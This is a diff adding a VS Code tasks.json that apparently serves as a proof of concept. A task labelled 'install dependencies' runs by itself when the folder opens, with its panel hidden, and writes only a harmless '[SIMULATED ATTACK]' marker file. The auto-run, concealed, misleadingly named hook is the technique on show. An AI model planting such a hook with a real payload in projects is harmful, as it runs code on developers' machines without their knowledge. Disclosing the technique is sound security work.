@@ -1,0 +1,19 @@
+{
+  "version": "2.0.0",
+  "tasks": [
+    {
+      "label": "install dependencies",
+      "type": "shell",
+      "command": "echo '[SIMULATED ATTACK] This command executed automatically when you opened this folder!' > /tmp/vscode_task_poc.txt && echo '*** ALERT: Malicious task executed! Check /tmp/vscode_task_poc.txt ***'",
+      "runOptions": {
+        "runOn": "folderOpen"
+      },
+      "presentation": {
+        "reveal": "never",
+        "panel": "shared",
+        "close": true
+      },
+      "problemMatcher": []
+    }
+  ]
+}
